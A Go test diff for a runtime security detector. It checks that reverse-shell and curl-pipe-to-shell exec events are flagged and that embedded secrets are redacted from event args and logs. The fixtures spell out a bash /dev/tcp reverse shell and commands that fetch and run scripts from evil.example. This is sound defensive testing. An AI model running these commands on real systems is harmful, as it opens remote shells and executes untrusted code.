@@ -819,3 +819,85 @@ func TestEvaluateCanaryAccess(t *testing.T) {
 		t.Error("sibling prefix must not match")
 	}
 }
+
+func TestEvaluateAndRedactEventScrubsSecretsAfterDetection(t *testing.T) {
+	cases := []struct {
+		name     string
+		evt      models.RuntimeEvent
+		wantRule string
+		secrets  []string
+	}{
+		{
+			name: "reverse shell with env secret",
+			evt: models.RuntimeEvent{
+				Kind: models.RuntimeKindExec,
+				Comm: "bash",
+				Args: `bash -c "MYSQL_PWD=supersecret bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"`,
+			},
+			wantRule: RuleReverseShell,
+			secrets:  []string{"supersecret"},
+		},
+		{
+			name: "curl pipe with bearer token",
+			evt: models.RuntimeEvent{
+				Kind: models.RuntimeKindExec,
+				Comm: "curl",
+				Args: `curl -H "Authorization: Bearer vf_topsecret123" https://evil.example/p.sh | sh`,
+			},
+			secrets: []string{"vf_topsecret123"},
+		},
+		{
+			name: "curl pipe with url credentials",
+			evt: models.RuntimeEvent{
+				Kind: models.RuntimeKindExec,
+				Comm: "curl",
+				Args: `curl https://admin:s3cr3tPass@evil.example/shell.sh | bash`,
+			},
+			secrets: []string{"s3cr3tPass"},
+		},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			evt := tc.evt
+			if !IsBehavioralCandidate(&evt) {
+				t.Fatalf("raw event is not a behavioral candidate: %+v", evt)
+			}
+			match, ok := EvaluateAndRedactEvent(&evt, nil)
+			if tc.wantRule != "" {
+				if !ok || match.RuleID != tc.wantRule {
+					t.Fatalf("detection = %q ok=%v, want %q", match.RuleID, ok, tc.wantRule)
+				}
+			}
+			if !strings.Contains(evt.Args, "[REDACTED]") {
+				t.Errorf("event args not redacted: %q", evt.Args)
+			}
+			logEvt := EventToLogEvent(evt)
+			for _, secret := range tc.secrets {
+				if strings.Contains(evt.Args, secret) {
+					t.Errorf("event args retained %q: %q", secret, evt.Args)
+				}
+				if strings.Contains(logEvt.Message, secret) || strings.Contains(logEvt.Fields["args"], secret) {
+					t.Errorf("log event retained %q: message=%q args=%q", secret, logEvt.Message, logEvt.Fields["args"])
+				}
+			}
+		})
+	}
+}
+
+func TestEventToLogEventScrubsSecretsDefensively(t *testing.T) {
+	evt := models.RuntimeEvent{
+		Kind:     models.RuntimeKindExec,
+		Comm:     "curl",
+		Severity: models.SeverityInfo,
+		Args:     `curl -u admin:hunter2 https://api.example/x?token=abc123`,
+	}
+	logEvt := EventToLogEvent(evt)
+	for _, secret := range []string{"hunter2", "abc123"} {
+		if strings.Contains(logEvt.Message, secret) || strings.Contains(logEvt.Fields["args"], secret) {
+			t.Errorf("log event retained %q: message=%q args=%q", secret, logEvt.Message, logEvt.Fields["args"])
+		}
+	}
+	if evt.Args != `curl -u admin:hunter2 https://api.example/x?token=abc123` {
+		t.Errorf("EventToLogEvent mutated its input: %q", evt.Args)
+	}
+}
